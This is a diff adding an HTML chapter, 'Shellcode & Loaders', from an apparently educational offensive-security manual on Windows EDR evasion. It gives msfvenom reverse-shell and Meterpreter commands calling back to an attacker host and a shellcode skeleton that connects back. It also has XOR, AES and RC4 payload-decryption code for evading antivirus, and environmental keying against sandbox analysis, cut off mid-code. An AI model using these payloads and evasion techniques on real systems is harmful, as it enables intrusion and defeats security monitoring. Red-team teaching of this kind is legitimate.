@@ -1,0 +1,503 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Shellcode & Loaders · Malek Abbes</title>
+<meta name="description" content="PIC fundamentals, staged vs stageless, encryption, environmental keying.">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' fill='%23d23c33'/%3E%3Ctext x='16' y='23' font-family='Georgia,serif' font-size='20' fill='%23f4f1e8' text-anchor='middle'%3ER%3C/text%3E%3C/svg%3E">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="assets/style.css">
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<div id="progress"></div>
+<header class="topbar">
+  <a class="brand" href="index.html">RING3 <span class="arrow">&#8594;</span> RING0</a>
+  <nav class="topnav">
+    <a href="index.html">Contents</a>
+    <a href="glossary.html">Glossary</a>
+    <a href="resources.html">Resources</a>
+    <a href="https://xmalekk.github.io/">Portfolio</a>
+    <a href="https://github.com/xMalekk/windows-internals">Source</a>
+  </nav>
+</header>
+<div class="layout">
+<aside class="rail-left"><div class="rail-head">Field Manual &middot; Contents</div><div class="rail-part">Begin Here</div><ul><li><a href="00-introduction.html"><span class="n">00</span><span>Introduction: The Descent</span></a></li></ul><div class="rail-part">Part I · Foundations</div><ul><li><a href="01-windows-architecture.html"><span class="n">01</span><span>Windows Architecture</span></a></li><li><a href="02-processes-threads-memory.html"><span class="n">02</span><span>Processes, Threads &amp; Memory</span></a></li><li><a href="03-pe-format.html"><span class="n">03</span><span>The PE Format</span></a></li><li><a href="04-dlls-and-loading.html"><span class="n">04</span><span>DLLs &amp; The Loader</span></a></li><li><a href="05-windows-apis-and-syscalls.html"><span class="n">05</span><span>Windows APIs &amp; The Syscall Path</span></a></li></ul><div class="rail-part">Part II · The Defensive Landscape</div><ul><li><a href="06-edr-architecture.html"><span class="n">06</span><span>EDR Architecture</span></a></li><li><a href="07-user-mode-hooks.html"><span class="n">07</span><span>User-Mode Hooking</span></a></li><li><a href="08-kernel-defenses.html"><span class="n">08</span><span>Kernel-Mode Defenses</span></a></li><li><a href="09-etw.html"><span class="n">09</span><span>ETW (Event Tracing for Windows)</span></a></li><li><a href="10-amsi.html"><span class="n">10</span><span>AMSI &amp; Script-Level Defenses</span></a></li></ul><div class="rail-part">Part III · Offensive Tradecraft</div><ul><li><a href="11-shellcode-and-loaders.html" class="active"><span class="n">11</span><span>Shellcode &amp; Loaders</span></a></li><li><a href="12-process-injection.html"><span class="n">12</span><span>Process Injection</span></a></li><li><a href="13-module-stomping.html"><span class="n">13</span><span>Module Stomping &amp; DLL Hollowing</span></a></li><li><a href="14-syscalls.html"><span class="n">14</span><span>Direct &amp; Indirect Syscalls</span></a></li><li><a href="15-unhooking.html"><span class="n">15</span><span>Unhooking Techniques</span></a></li><li><a href="16-call-stack-spoofing.html"><span class="n">16</span><span>Call Stack Spoofing</span></a></li><li><a href="17-sleep-obfuscation.html"><span class="n">17</span><span>Sleep Obfuscation</span></a></li><li><a href="18-amsi-etw-bypass.html"><span class="n">18</span><span>AMSI &amp; ETW Bypasses</span></a></li><li><a href="19-c2-frameworks.html"><span class="n">19</span><span>C2 Frameworks &amp; Infrastructure</span></a></li></ul><div class="rail-part">Part IV · Delivery &amp; Post-Exploitation</div><ul><li><a href="20-initial-access.html"><span class="n">20</span><span>Initial Access &amp; Delivery</span></a></li><li><a href="21-post-exploitation.html"><span class="n">21</span><span>Post-Exploitation Tradecraft</span></a></li></ul><div class="rail-part">Part V · Exploit Development</div><ul><li><a href="22-exploit-dev-foundations.html"><span class="n">22</span><span>Exploit Development Foundations</span></a></li></ul><div class="rail-part">Reference</div><ul><li><a href="glossary.html"><span class="n">§</span><span>Glossary</span></a></li><li><a href="resources.html"><span class="n">§</span><span>Resources</span></a></li></ul></aside>
+<main id="main" class="chapter">
+  <nav class="lessonbar"><a href="10-amsi.html">&#8592; AMSI &amp; Script-Level Defenses</a><a href="12-process-injection.html">Process Injection &#8594;</a></nav>
+  <span class="kicker">Part III · OFFENSIVE TRADECRAFT · Chapter 11 &middot; 10 min read</span>
+  <h1>Shellcode &amp; Loaders</h1>
+  <article class="prose">
+<h2 id="what-is-shellcode">What Is Shellcode?</h2>
+<p>Shellcode is raw machine code - no PE headers, no imports, no loader. It's a blob of bytes that can execute at any memory address. The name comes from its original purpose: spawning a shell. Today it can do anything - download a beacon, inject into processes, dump credentials.</p>
+<div class="highlight"><pre><span></span><code>EXE/DLL:
+  Has PE headers, import table, sections
+  Needs the Windows loader to set it up
+  Runs only from a properly loaded image
+
+Shellcode:
+  Raw instructions, no structure
+  Resolves its own dependencies at runtime
+  Runs from any memory address (position independent)
+</code></pre></div>
+
+<h2 id="position-independent-code-pic">Position-Independent Code (PIC)</h2>
+<p>Shellcode must be <strong>position-independent</strong> - it can't rely on being loaded at a specific address because the attacker doesn't control where it lands in memory.</p>
+<p><strong>What makes code position-dependent (breaks as shellcode):</strong></p>
+<div class="highlight"><pre><span></span><code><span class="c1">; Absolute address - only works if loaded at a specific base</span>
+<span class="nf">mov</span><span class="w"> </span><span class="no">rax</span><span class="p">,</span><span class="w"> </span><span class="mi">0x7FF6F0001234</span><span class="w">    </span><span class="c1">; hardcoded address</span>
+<span class="nf">call</span><span class="w"> </span><span class="no">rax</span>
+
+<span class="c1">; Absolute data reference</span>
+<span class="nf">lea</span><span class="w"> </span><span class="no">rax</span><span class="p">,</span><span class="w"> </span><span class="p">[</span><span class="mi">0x7FF6F0005000</span><span class="p">]</span><span class="w">  </span><span class="c1">; hardcoded data address</span>
+</code></pre></div>
+
+<p><strong>What makes code position-independent (works as shellcode):</strong></p>
+<div class="highlight"><pre><span></span><code><span class="c1">; RIP-relative addressing - works regardless of where the code is loaded</span>
+<span class="nf">lea</span><span class="w"> </span><span class="no">rax</span><span class="p">,</span><span class="w"> </span><span class="p">[</span><span class="no">rip</span><span class="w"> </span><span class="err">+</span><span class="w"> </span><span class="mi">0x20</span><span class="p">]</span><span class="w">      </span><span class="c1">; address relative to current instruction</span>
+<span class="nf">call</span><span class="w"> </span><span class="no">rax</span>
+
+<span class="c1">; Delta offset technique (x86)</span>
+<span class="nf">call</span><span class="w"> </span><span class="no">delta</span><span class="w">                  </span><span class="c1">; pushes next instruction's address onto stack</span>
+<span class="nl">delta:</span>
+<span class="nf">pop</span><span class="w"> </span><span class="no">ebx</span><span class="w">                    </span><span class="c1">; ebx = address of this instruction</span>
+<span class="c1">; Now ebx is a known reference point - calculate everything relative to it</span>
+</code></pre></div>
+
+<p>On x86-64, RIP-relative addressing is native, so PIC is easier than on x86-32 where the delta offset technique was required.</p>
+<h3 id="rules-for-writing-pic">Rules for Writing PIC</h3>
+<ol>
+<li><strong>No global variables</strong> - use stack or dynamically allocated memory</li>
+<li><strong>No absolute addresses</strong> - use RIP-relative addressing</li>
+<li><strong>No import table</strong> - resolve all APIs at runtime (walk PEB → find DLL → parse exports)</li>
+<li><strong>No string literals in .rdata</strong> - embed strings on the stack or inline</li>
+<li><strong>No relocations</strong> - everything must be self-contained</li>
+</ol>
+<h2 id="shellcode-generation">Shellcode Generation</h2>
+<h3 id="msfvenom-metasploit">msfvenom (Metasploit)</h3>
+<div class="highlight"><pre><span></span><code><span class="c1"># Windows x64 reverse shell</span>
+msfvenom<span class="w"> </span>-p<span class="w"> </span>windows/x64/shell_reverse_tcp<span class="w"> </span><span class="nv">LHOST</span><span class="o">=</span><span class="m">10</span>.10.10.1<span class="w"> </span><span class="nv">LPORT</span><span class="o">=</span><span class="m">4444</span><span class="w"> </span>-f<span class="w"> </span>c
+
+<span class="c1"># Meterpreter beacon (staged)</span>
+msfvenom<span class="w"> </span>-p<span class="w"> </span>windows/x64/meterpreter/reverse_tcp<span class="w"> </span><span class="nv">LHOST</span><span class="o">=</span><span class="m">10</span>.10.10.1<span class="w"> </span><span class="nv">LPORT</span><span class="o">=</span><span class="m">4444</span><span class="w"> </span>-f<span class="w"> </span>raw<span class="w"> </span>-o<span class="w"> </span>payload.bin
+
+<span class="c1"># Stageless meterpreter</span>
+msfvenom<span class="w"> </span>-p<span class="w"> </span>windows/x64/meterpreter_reverse_tcp<span class="w"> </span><span class="nv">LHOST</span><span class="o">=</span><span class="m">10</span>.10.10.1<span class="w"> </span><span class="nv">LPORT</span><span class="o">=</span><span class="m">4444</span><span class="w"> </span>-f<span class="w"> </span>raw<span class="w"> </span>-o<span class="w"> </span>payload.bin
+
+<span class="c1"># Output formats: c, csharp, python, raw, hex, base64, exe, dll, etc.</span>
+</code></pre></div>
+
+<h3 id="cobalt-strike">Cobalt Strike</h3>
+<div class="highlight"><pre><span></span><code>Attacks → Packages → Windows Executable (S)  → stageless beacon
+Attacks → Packages → Payload Generator       → raw shellcode
+
+Payloads → Stager      → small (~4KB), downloads full beacon
+Payloads → Stageless   → full beacon embedded (~300KB)
+</code></pre></div>
+
+<h3 id="donut">Donut</h3>
+<p>Converts .NET assemblies, EXEs, and DLLs into PIC shellcode:</p>
+<div class="highlight"><pre><span></span><code><span class="c1"># Convert a .NET EXE to shellcode</span>
+donut<span class="w"> </span>-i<span class="w"> </span>Rubeus.exe<span class="w"> </span>-o<span class="w"> </span>rubeus.bin
+
+<span class="c1"># With specific arguments</span>
+donut<span class="w"> </span>-i<span class="w"> </span>Seatbelt.exe<span class="w"> </span>-o<span class="w"> </span>seatbelt.bin<span class="w"> </span>-p<span class="w"> </span><span class="s2">"-group=all"</span>
+
+<span class="c1"># Convert a DLL</span>
+donut<span class="w"> </span>-i<span class="w"> </span>payload.dll<span class="w"> </span>-o<span class="w"> </span>payload.bin<span class="w"> </span>-m<span class="w"> </span>DllMain
+</code></pre></div>
+
+<p>Donut handles all the PIC bootstrapping: it embeds a mini PE loader that resolves imports, processes relocations, and calls the entry point - all from shellcode.</p>
+<h3 id="custom-shellcode">Custom Shellcode</h3>
+<p>Writing shellcode from scratch in assembly:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">; x64 Windows shellcode skeleton</span>
+<span class="c1">; 1. Find kernel32.dll base via PEB</span>
+<span class="c1">; 2. Parse export table to find GetProcAddress and LoadLibraryA</span>
+<span class="c1">; 3. Use those to resolve everything else</span>
+
+<span class="nf">section</span><span class="w"> </span><span class="no">.text</span>
+<span class="nf">global</span><span class="w"> </span><span class="no">_start</span>
+
+<span class="nl">_start:</span>
+<span class="w">    </span><span class="c1">; Get PEB</span>
+<span class="w">    </span><span class="nf">mov</span><span class="w"> </span><span class="no">rax</span><span class="p">,</span><span class="w"> </span><span class="no">gs</span><span class="p">:[</span><span class="mi">0x60</span><span class="p">]</span><span class="w">          </span><span class="c1">; TEB-&gt;PEB</span>
+
+<span class="w">    </span><span class="c1">; Get PEB-&gt;Ldr</span>
+<span class="w">    </span><span class="nf">mov</span><span class="w"> </span><span class="no">rax</span><span class="p">,</span><span class="w"> </span><span class="p">[</span><span class="no">rax</span><span class="w"> </span><span class="err">+</span><span class="w"> </span><span class="mi">0x18</span><span class="p">]</span><span class="w">       </span><span class="c1">; PEB-&gt;Ldr</span>
+
+<span class="w">    </span><span class="c1">; Get InMemoryOrderModuleList</span>
+<span class="w">    </span><span class="nf">mov</span><span class="w"> </span><span class="no">rax</span><span class="p">,</span><span class="w"> </span><span class="p">[</span><span class="no">rax</span><span class="w"> </span><span class="err">+</span><span class="w"> </span><span class="mi">0x20</span><span class="p">]</span><span class="w">       </span><span class="c1">; Ldr-&gt;InMemoryOrderModuleList.Flink</span>
+<span class="w">    </span><span class="c1">; First entry = EXE</span>
+<span class="w">    </span><span class="nf">mov</span><span class="w"> </span><span class="no">rax</span><span class="p">,</span><span class="w"> </span><span class="p">[</span><span class="no">rax</span><span class="p">]</span><span class="w">              </span><span class="c1">; Second = ntdll.dll</span>
+<span class="w">    </span><span class="nf">mov</span><span class="w"> </span><span class="no">rax</span><span class="p">,</span><span class="w"> </span><span class="p">[</span><span class="no">rax</span><span class="p">]</span><span class="w">              </span><span class="c1">; Third = kernel32.dll</span>
+<span class="w">    </span><span class="nf">mov</span><span class="w"> </span><span class="no">rax</span><span class="p">,</span><span class="w"> </span><span class="p">[</span><span class="no">rax</span><span class="w"> </span><span class="err">+</span><span class="w"> </span><span class="mi">0x20</span><span class="p">]</span><span class="w">       </span><span class="c1">; DllBase = kernel32 base address</span>
+
+<span class="w">    </span><span class="c1">; Now parse kernel32's export table to find GetProcAddress</span>
+<span class="w">    </span><span class="c1">; Then use GetProcAddress to find LoadLibraryA</span>
+<span class="w">    </span><span class="c1">; Then load ws2_32.dll for networking</span>
+<span class="w">    </span><span class="c1">; Then connect back to attacker</span>
+<span class="w">    </span><span class="c1">; ...</span>
+</code></pre></div>
+
+<h2 id="staged-vs-stageless">Staged vs Stageless</h2>
+<h3 id="staged">Staged</h3>
+<div class="diagram"><div class="diagram-cap">Staged payload</div><div class="flow"><div class="node">Loader<span class="ns">your code</span></div><span class="arr">&#8594;</span><div class="node">Stager<span class="ns">~4 KB &middot; downloads the beacon from C2</span></div><span class="arr">&#8594;</span><div class="node hl">Full Beacon<span class="ns">~300 KB &middot; full C2 client</span></div></div></div>
+
+<p><strong>Pros:</strong></p>
+<ul>
+<li>Small initial payload (easier to deliver, less to encrypt/obfuscate)</li>
+<li>Beacon stays on server until needed</li>
+</ul>
+<p><strong>Cons:</strong></p>
+<ul>
+<li>Network request during staging (detectable)</li>
+<li>If C2 is down, staging fails - no beacon</li>
+<li>Two-stage process = more opportunities for detection</li>
+</ul>
+<h3 id="stageless">Stageless</h3>
+<div class="diagram"><div class="diagram-cap">Stageless payload</div><div class="flow"><div class="node">Loader<span class="ns">your code</span></div><span class="arr">&#8594;</span><div class="node hl">Full Beacon<span class="ns">~300 KB &middot; embedded in the loader</span></div></div></div>
+
+<p><strong>Pros:</strong></p>
+<ul>
+<li>No staging network request</li>
+<li>Works even if C2 is temporarily down (beacon retries)</li>
+<li>One step - less complexity</li>
+</ul>
+<p><strong>Cons:</strong></p>
+<ul>
+<li>Larger payload (more to encrypt, obfuscate, and deliver)</li>
+<li>Full beacon signature embedded in the loader</li>
+</ul>
+<h2 id="shellcode-encryption">Shellcode Encryption</h2>
+<p>Raw shellcode contains recognizable byte patterns that AV/EDR match. Encryption makes it unrecognizable until runtime.</p>
+<h3 id="xor-encryption">XOR Encryption</h3>
+<p>Simplest - each byte XORed with a key:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// Encrypt (done offline, before deployment)</span>
+<span class="kt">void</span><span class="w"> </span><span class="nf">xor_encrypt</span><span class="p">(</span><span class="kt">unsigned</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="n">data</span><span class="p">,</span><span class="w"> </span><span class="kt">size_t</span><span class="w"> </span><span class="n">len</span><span class="p">,</span><span class="w"> </span><span class="kt">unsigned</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="n">key</span><span class="p">,</span><span class="w"> </span><span class="kt">size_t</span><span class="w"> </span><span class="n">key_len</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kt">size_t</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="n">len</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="o">++</span><span class="p">)</span>
+<span class="w">        </span><span class="n">data</span><span class="p">[</span><span class="n">i</span><span class="p">]</span><span class="w"> </span><span class="o">^=</span><span class="w"> </span><span class="n">key</span><span class="p">[</span><span class="n">i</span><span class="w"> </span><span class="o">%</span><span class="w"> </span><span class="n">key_len</span><span class="p">];</span>
+<span class="p">}</span>
+
+<span class="c1">// Decrypt (done at runtime in the loader)</span>
+<span class="c1">// Same function - XOR is its own inverse</span>
+<span class="kt">void</span><span class="w"> </span><span class="nf">xor_decrypt</span><span class="p">(</span><span class="kt">unsigned</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="n">data</span><span class="p">,</span><span class="w"> </span><span class="kt">size_t</span><span class="w"> </span><span class="n">len</span><span class="p">,</span><span class="w"> </span><span class="kt">unsigned</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="n">key</span><span class="p">,</span><span class="w"> </span><span class="kt">size_t</span><span class="w"> </span><span class="n">key_len</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kt">size_t</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="n">len</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="o">++</span><span class="p">)</span>
+<span class="w">        </span><span class="n">data</span><span class="p">[</span><span class="n">i</span><span class="p">]</span><span class="w"> </span><span class="o">^=</span><span class="w"> </span><span class="n">key</span><span class="p">[</span><span class="n">i</span><span class="w"> </span><span class="o">%</span><span class="w"> </span><span class="n">key_len</span><span class="p">];</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p><strong>Single-byte XOR is trivially broken</strong> - automated tools try all 256 keys. Use a multi-byte key:</p>
+<div class="highlight"><pre><span></span><code><span class="kt">unsigned</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="n">key</span><span class="p">[]</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="mh">0xDE</span><span class="p">,</span><span class="w"> </span><span class="mh">0xAD</span><span class="p">,</span><span class="w"> </span><span class="mh">0xBE</span><span class="p">,</span><span class="w"> </span><span class="mh">0xEF</span><span class="p">,</span><span class="w"> </span><span class="mh">0xCA</span><span class="p">,</span><span class="w"> </span><span class="mh">0xFE</span><span class="w"> </span><span class="p">};</span>
+<span class="n">xor_encrypt</span><span class="p">(</span><span class="n">shellcode</span><span class="p">,</span><span class="w"> </span><span class="n">shellcode_len</span><span class="p">,</span><span class="w"> </span><span class="n">key</span><span class="p">,</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="n">key</span><span class="p">));</span>
+</code></pre></div>
+
+<h3 id="aes-encryption">AES Encryption</h3>
+<p>Stronger - industry standard, no statistical weaknesses:</p>
+<div class="highlight"><pre><span></span><code><span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;windows.h&gt;</span>
+<span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;bcrypt.h&gt;</span>
+<span class="cp">#pragma comment(lib, "bcrypt.lib")</span>
+
+<span class="kt">void</span><span class="w"> </span><span class="nf">aes_decrypt</span><span class="p">(</span><span class="kt">unsigned</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="n">ciphertext</span><span class="p">,</span><span class="w"> </span><span class="n">DWORD</span><span class="w"> </span><span class="n">ct_len</span><span class="p">,</span>
+<span class="w">                 </span><span class="kt">unsigned</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="n">key</span><span class="p">,</span><span class="w"> </span><span class="kt">unsigned</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="n">iv</span><span class="p">,</span>
+<span class="w">                 </span><span class="kt">unsigned</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="n">plaintext</span><span class="p">,</span><span class="w"> </span><span class="n">DWORD</span><span class="w"> </span><span class="o">*</span><span class="n">pt_len</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">BCRYPT_ALG_HANDLE</span><span class="w"> </span><span class="n">hAlg</span><span class="p">;</span>
+<span class="w">    </span><span class="n">BCRYPT_KEY_HANDLE</span><span class="w"> </span><span class="n">hKey</span><span class="p">;</span>
+
+<span class="w">    </span><span class="n">BCryptOpenAlgorithmProvider</span><span class="p">(</span><span class="o">&amp;</span><span class="n">hAlg</span><span class="p">,</span><span class="w"> </span><span class="n">BCRYPT_AES_ALGORITHM</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">);</span>
+<span class="w">    </span><span class="n">BCryptSetProperty</span><span class="p">(</span><span class="n">hAlg</span><span class="p">,</span><span class="w"> </span><span class="n">BCRYPT_CHAINING_MODE</span><span class="p">,</span><span class="w"> </span><span class="p">(</span><span class="n">PUCHAR</span><span class="p">)</span><span class="n">BCRYPT_CHAIN_MODE_CBC</span><span class="p">,</span>
+<span class="w">                      </span><span class="k">sizeof</span><span class="p">(</span><span class="n">BCRYPT_CHAIN_MODE_CBC</span><span class="p">),</span><span class="w"> </span><span class="mi">0</span><span class="p">);</span>
+<span class="w">    </span><span class="n">BCryptGenerateSymmetricKey</span><span class="p">(</span><span class="n">hAlg</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">hKey</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">key</span><span class="p">,</span><span class="w"> </span><span class="mi">32</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">);</span>
+
+<span class="w">    </span><span class="n">BCryptDecrypt</span><span class="p">(</span><span class="n">hKey</span><span class="p">,</span><span class="w"> </span><span class="n">ciphertext</span><span class="p">,</span><span class="w"> </span><span class="n">ct_len</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">iv</span><span class="p">,</span><span class="w"> </span><span class="mi">16</span><span class="p">,</span><span class="w"> </span><span class="n">plaintext</span><span class="p">,</span><span class="w"> </span><span class="n">ct_len</span><span class="p">,</span><span class="w"> </span><span class="n">pt_len</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">);</span>
+
+<span class="w">    </span><span class="n">BCryptDestroyKey</span><span class="p">(</span><span class="n">hKey</span><span class="p">);</span>
+<span class="w">    </span><span class="n">BCryptCloseAlgorithmProvider</span><span class="p">(</span><span class="n">hAlg</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">);</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<h3 id="rc4-encryption">RC4 Encryption</h3>
+<p>Often used because it's trivial to implement (no external library needed):</p>
+<div class="highlight"><pre><span></span><code><span class="kt">void</span><span class="w"> </span><span class="nf">rc4</span><span class="p">(</span><span class="kt">unsigned</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="n">data</span><span class="p">,</span><span class="w"> </span><span class="kt">size_t</span><span class="w"> </span><span class="n">len</span><span class="p">,</span><span class="w"> </span><span class="kt">unsigned</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="n">key</span><span class="p">,</span><span class="w"> </span><span class="kt">size_t</span><span class="w"> </span><span class="n">key_len</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">unsigned</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="n">S</span><span class="p">[</span><span class="mi">256</span><span class="p">];</span>
+<span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kt">int</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="mi">256</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="o">++</span><span class="p">)</span><span class="w"> </span><span class="n">S</span><span class="p">[</span><span class="n">i</span><span class="p">]</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">i</span><span class="p">;</span>
+
+<span class="w">    </span><span class="kt">int</span><span class="w"> </span><span class="n">j</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span>
+<span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kt">int</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="mi">256</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="o">++</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">j</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">j</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">S</span><span class="p">[</span><span class="n">i</span><span class="p">]</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">key</span><span class="p">[</span><span class="n">i</span><span class="w"> </span><span class="o">%</span><span class="w"> </span><span class="n">key_len</span><span class="p">])</span><span class="w"> </span><span class="o">%</span><span class="w"> </span><span class="mi">256</span><span class="p">;</span>
+<span class="w">        </span><span class="kt">unsigned</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="n">tmp</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">S</span><span class="p">[</span><span class="n">i</span><span class="p">];</span><span class="w"> </span><span class="n">S</span><span class="p">[</span><span class="n">i</span><span class="p">]</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">S</span><span class="p">[</span><span class="n">j</span><span class="p">];</span><span class="w"> </span><span class="n">S</span><span class="p">[</span><span class="n">j</span><span class="p">]</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">tmp</span><span class="p">;</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="kt">int</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w"> </span><span class="n">j</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span>
+<span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kt">size_t</span><span class="w"> </span><span class="n">n</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w"> </span><span class="n">n</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="n">len</span><span class="p">;</span><span class="w"> </span><span class="n">n</span><span class="o">++</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">i</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="mi">1</span><span class="p">)</span><span class="w"> </span><span class="o">%</span><span class="w"> </span><span class="mi">256</span><span class="p">;</span>
+<span class="w">        </span><span class="n">j</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">j</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">S</span><span class="p">[</span><span class="n">i</span><span class="p">])</span><span class="w"> </span><span class="o">%</span><span class="w"> </span><span class="mi">256</span><span class="p">;</span>
+<span class="w">        </span><span class="kt">unsigned</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="n">tmp</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">S</span><span class="p">[</span><span class="n">i</span><span class="p">];</span><span class="w"> </span><span class="n">S</span><span class="p">[</span><span class="n">i</span><span class="p">]</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">S</span><span class="p">[</span><span class="n">j</span><span class="p">];</span><span class="w"> </span><span class="n">S</span><span class="p">[</span><span class="n">j</span><span class="p">]</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">tmp</span><span class="p">;</span>
+<span class="w">        </span><span class="n">data</span><span class="p">[</span><span class="n">n</span><span class="p">]</span><span class="w"> </span><span class="o">^=</span><span class="w"> </span><span class="n">S</span><span class="p">[(</span><span class="n">S</span><span class="p">[</span><span class="n">i</span><span class="p">]</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">S</span><span class="p">[</span><span class="n">j</span><span class="p">])</span><span class="w"> </span><span class="o">%</span><span class="w"> </span><span class="mi">256</span><span class="p">];</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<h2 id="environmental-keying">Environmental Keying</h2>
+<p>Derive the decryption key from the target environment so the payload only works on the intended target. On a sandbox or analyst's machine, wrong key → garbage shellcode → crash, not analysis.</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// Key = SHA256 of hostname + domain</span>
+<span class="kt">char</span><span class="w"> </span><span class="n">hostname</span><span class="p">[</span><span class="mi">256</span><span class="p">],</span><span class="w"> </span><span class="n">domain</span><span class="p">[</span><span class="mi">256</span><span class="p">];</span>
+<span class="n">GetComputerNameA</span><span class="p">(</span><span class="n">hostname</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">len</span><span class="p">);</span>
+<span class="n">GetEnvironmentVariableA</span><span class="p">(</span><span class="s">"USERDOMAIN"</span><span class="p">,</span><span class="w"> </span><span class="n">domain</span><span class="p">,</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="n">domain</span><span class="p">));</span>
+
